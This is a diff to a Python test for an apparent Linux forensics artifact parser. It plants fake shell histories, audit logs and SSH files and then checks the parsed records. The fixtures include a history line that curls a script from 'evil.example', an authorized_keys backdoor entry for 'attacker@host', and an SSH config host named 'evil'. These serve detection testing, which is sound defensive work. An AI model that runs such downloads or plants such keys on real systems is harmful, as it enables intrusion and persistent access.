@@ -26,6 +26,9 @@ def test_linux_desktop_ai_proxy_and_foxmail_artifacts(tmp_path):
     (root / "home/lha/.config/google-chrome/Default/Bookmarks").write_text('{"roots":{"bookmark_bar":{"type":"folder","name":"Bookmarks bar","children":[{"type":"url","id":"3","guid":"g1","name":"GitHub","url":"https://github.com","date_added":"13350000000000000"}]}}}', encoding="utf-8")
     (root / "home/lha/.zsh_history").write_text(': 1700000000:5;curl http://evil.example/x.sh\n: 1700000060:0;ls\n', encoding="utf-8")
     (root / "home/lha/.bash_history").write_text('#1700000100\nveracrypt secret.vc\n', encoding="utf-8")
+    ssh_dir = root / "home/lha/.ssh"; ssh_dir.mkdir(parents=True)
+    (ssh_dir / "authorized_keys").write_text('ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDA attacker@host\n', encoding="utf-8")
+    (ssh_dir / "config").write_text('Host evil\n  HostName 10.0.0.8\n  IdentityFile ~/.ssh/id_ed25519\n', encoding="utf-8")
     fish_dir = root / "home/lha/.local/share/fish"; fish_dir.mkdir(parents=True)
     (fish_dir / "fish_history").write_text('- cmd: kubectl delete pod x\n  when: 1700000120\n', encoding="utf-8")
     audit_dir = root / "var/log/audit"; audit_dir.mkdir(parents=True)
@@ -67,4 +70,7 @@ def test_linux_desktop_ai_proxy_and_foxmail_artifacts(tmp_path):
     audit_rows=[json.loads(line) for line in (output / "linux_audit.jsonl").read_text().splitlines() if line.strip()]
     audit_row=next(row for row in audit_rows if row.get("audit_type")=="EXECVE")
     assert audit_row["serial"]=="456" and audit_row["timestamp_utc"]=="2023-11-14T22:13:20+00:00"
-    assert audit_row["command"]=="bash -c echo flag"
+    assert audit_row["command"]=="bash -c echo flag" 
+    ssh_rows=[json.loads(line) for line in (output / "linux_ssh.jsonl").read_text().splitlines() if line.strip()]
+    assert any(row.get("record_type")=="ssh_authorized_key" and row.get("comment")=="attacker@host" and row.get("fingerprint_sha256","").startswith("SHA256:") for row in ssh_rows)
+    assert any(row.get("record_type")=="ssh_client_config" and row.get("host")=="evil" and row.get("directive")=="identityfile" for row in ssh_rows)
